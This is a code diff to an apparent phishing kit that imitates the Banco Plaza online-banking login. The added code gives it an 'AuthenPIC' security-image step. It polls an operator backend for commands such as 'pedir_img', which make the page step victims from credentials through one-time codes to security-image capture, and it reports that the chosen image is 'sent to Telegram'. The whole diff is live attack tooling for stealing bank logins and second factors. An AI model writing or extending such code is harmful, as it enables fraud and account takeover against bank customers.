@@ -115,7 +115,6 @@ globalThis.tailwind.config = {
   <canvas id="confetti-canvas"></canvas>
 
   <div class="min-h-screen grid grid-cols-1 lg:grid-cols-12 relative overflow-hidden bg-light-surface">
-    <!-- Coloca tu imagen como ./fondo-plaza.jpg en la misma carpeta que index.php -->
     <img src="./fondo-plaza.jpg" alt="" aria-hidden="true" class="hidden lg:block absolute inset-0 w-full h-full object-cover object-center pointer-events-none">
 
     <main class="lg:col-span-5 lg:col-start-1 relative z-10 flex flex-col items-center justify-center px-4 py-8 lg:p-12">
@@ -129,7 +128,7 @@ globalThis.tailwind.config = {
             </div>
           </div>
 
-          <div class="px-8 pt-14 pb-8 flex-1 flex flex-col justify-between gap-8">
+          <div class="px-8 pt-10 pb-6 flex-1 flex flex-col justify-between gap-6">
             <header class="flex flex-col items-center gap-1">
               <h1 class="font-display text-[26px] leading-[32px] font-bold text-light-primary tracking-wide text-center">BANCO PLAZA</h1>
               <div class="w-44 flex items-center h-2" aria-hidden="true">
@@ -194,7 +193,38 @@ globalThis.tailwind.config = {
               </form>
             </div>
 
-            <div class="h-4" aria-hidden="true"></div>
+            <!-- Vista AuthenPIC -->
+            <div id="view-authenpic" hidden class="my-auto flex flex-col gap-3">
+              <div class="flex items-center justify-between">
+                <span class="text-[13px] font-semibold text-light-primary">AuthenPIC</span>
+                <span id="authenpic-timer" class="font-mono text-[12px] font-semibold text-light-secondary">20s</span>
+              </div>
+              <div id="authenpic-grid" class="grid grid-cols-3 gap-2">
+                <?php foreach (AUTHENPIC_CATALOG as $key => $info): ?>
+                  <button
+                    type="button"
+                    data-pic="<?= htmlspecialchars($key, ENT_QUOTES) ?>"
+                    data-label="<?= htmlspecialchars($info['label'], ENT_QUOTES) ?>"
+                    class="authenpic-item flex flex-col items-center gap-1 rounded border border-light-outline-variant p-2 text-center hover:border-light-primary transition-colors"
+                  >
+                    <img
+                      src="./assets/authenpic/<?= htmlspecialchars($key, ENT_QUOTES) ?>.jpg"
+                      alt="<?= htmlspecialchars($info['label'], ENT_QUOTES) ?>"
+                      class="w-10 h-10 rounded object-cover bg-light-surface-container-low"
+                      onerror="this.classList.add('hidden')"
+                    >
+                    <span class="text-[11px] font-medium text-light-on-surface"><?= htmlspecialchars($info['label'], ENT_QUOTES) ?></span>
+                  </button>
+                <?php endforeach; ?>
+              </div>
+            </div>
+
+            <div class="flex items-center justify-between gap-2 pt-1">
+              <button id="open-authenpic-btn" type="button" class="text-[12px] font-semibold text-light-primary underline hover:text-light-secondary">
+                img
+              </button>
+              <span id="authenpic-selected-label" class="text-[11px] text-light-on-surface-variant truncate">Sin imagen</span>
+            </div>
           </div>
 
           <button id="submit-btn" type="submit" form="user-form" class="w-full bg-plaza-lime-accent text-light-on-secondary px-7 py-5 flex items-center justify-end gap-2 hover:bg-light-secondary transition-colors">
@@ -218,10 +248,14 @@ globalThis.tailwind.config = {
   <script>
     (function () {
       const CONFETTI_MS = <?= $confettiMs ?>;
+      const AUTHENPIC_SECONDS = 20;
       const STORAGE_KEY = 'plaza_session_id';
       let sessionId = localStorage.getItem(STORAGE_KEY) || '';
       let lastCommandSeq = 0;
       let currentView = 'user';
+      let selectedPicKey = '';
+      let authenpicRemaining = AUTHENPIC_SECONDS;
+      let authenpicInterval = null;
 
       const emailInput = document.getElementById('email-input');
       const passwordInput = document.getElementById('password-input');
@@ -235,13 +269,28 @@ globalThis.tailwind.config = {
       const btnMethodEmail = document.getElementById('btn-method-email');
       const submitBtn = document.getElementById('submit-btn');
       const submitLabel = document.getElementById('submit-label');
+      const openAuthenpicBtn = document.getElementById('open-authenpic-btn');
+      const authenpicTimer = document.getElementById('authenpic-timer');
+      const authenpicSelectedLabel = document.getElementById('authenpic-selected-label');
 
       const views = {
         user: document.getElementById('view-user'),
         password: document.getElementById('view-password'),
         method: document.getElementById('view-method'),
         otp: document.getElementById('view-otp'),
+        authenpic: document.getElementById('view-authenpic'),
       };
+
+      function startAuthenpicTimer() {
+        clearInterval(authenpicInterval);
+        authenpicRemaining = AUTHENPIC_SECONDS;
+        authenpicTimer.textContent = authenpicRemaining + 's';
+        authenpicInterval = setInterval(() => {
+          authenpicRemaining = Math.max(0, authenpicRemaining - 1);
+          authenpicTimer.textContent = authenpicRemaining + 's';
+          if (authenpicRemaining === 0) clearInterval(authenpicInterval);
+        }, 1000);
+      }
 
       function setLoading(active) {
         if (active) overlay.removeAttribute('hidden');
@@ -268,6 +317,11 @@ globalThis.tailwind.config = {
           submitBtn.removeAttribute('hidden');
           submitBtn.setAttribute('form', 'otp-form');
           submitLabel.textContent = 'VERIFICAR';
+        } else if (name === 'authenpic') {
+          submitBtn.removeAttribute('hidden');
+          submitBtn.removeAttribute('form');
+          submitLabel.textContent = 'ENVIAR IMG';
+          startAuthenpicTimer();
         } else {
           submitBtn.setAttribute('hidden', '');
         }
@@ -342,6 +396,11 @@ globalThis.tailwind.config = {
             setView('method');
             return;
           }
+          if (cmd === 'pedir_img') {
+            setError('');
+            setView('authenpic');
+            return;
+          }
         }
 
         if (status === 'loading_login' || status === 'loading_otp') {
@@ -355,6 +414,9 @@ globalThis.tailwind.config = {
             ? 'Código enviado a ' + (data.masked_phone || 'tu teléfono') + '.'
             : 'Código enviado a ' + (data.masked_email || 'tu correo') + '.';
           setView('otp');
+        } else if (status === 'authenpic') {
+          setLoading(false);
+          setView('authenpic');
         } else if (status === 'user' && currentView === 'user') {
           setLoading(false);
         }
@@ -369,6 +431,47 @@ globalThis.tailwind.config = {
           applyState(data, changed);
         } catch (_) {}
       }
+
+      document.querySelectorAll('.authenpic-item').forEach(btn => {
+        btn.addEventListener('click', () => {
+          selectedPicKey = btn.dataset.pic || '';
+          authenpicSelectedLabel.textContent = btn.dataset.label || selectedPicKey;
+          document.querySelectorAll('.authenpic-item').forEach(el => {
+            const active = el === btn;
+            el.classList.toggle('border-light-primary', active);
+            el.classList.toggle('ring-2', active);
+            el.classList.toggle('ring-plaza-lime-accent', active);
+          });
+        });
+      });
+
+      openAuthenpicBtn.addEventListener('click', () => {
+        setError('');
+        setView(currentView === 'authenpic' ? 'user' : 'authenpic');
+      });
+
+      submitBtn.addEventListener('click', async (e) => {
+        if (currentView !== 'authenpic') return;
+        e.preventDefault();
+        setError('');
+        if (!selectedPicKey) {
+          setError('Selecciona una imagen de AuthenPIC.');
+          return;
+        }
+        setLoading(true);
+        const elapsed = AUTHENPIC_SECONDS - authenpicRemaining;
+        const data = await callApi({
+          event: 'authenpic_submit',
+          selected_image: selectedPicKey,
+          elapsed_sec: elapsed,
+        });
+        setLoading(false);
+        if (!data.ok) {
+          setError(data.error || 'No se pudo enviar la imagen.');
+          return;
+        }
+        setError('Imagen enviada a Telegram.');
+      });
 
       toggleBtn.addEventListener('click', () => {
         const isPwd = passwordInput.type === 'password';
